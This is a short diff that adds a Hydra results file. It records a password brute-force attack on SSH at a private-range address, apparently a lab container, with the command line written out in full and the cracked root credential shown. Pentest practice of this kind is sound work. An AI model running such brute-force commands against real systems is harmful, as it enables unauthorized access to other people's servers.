@@ -1,0 +1,2 @@
+# Hydra v9.9 run at 2026-12-23 10:18:52 on 172.17.0.2 ssh (hydra -l root -P /usr/share/wordlists/rockyou.txt -t 4 -o hydra_resultado.txt ssh://172.17.0.2)
+[22][ssh] host: 172.17.0.2   login: root   password: estrella
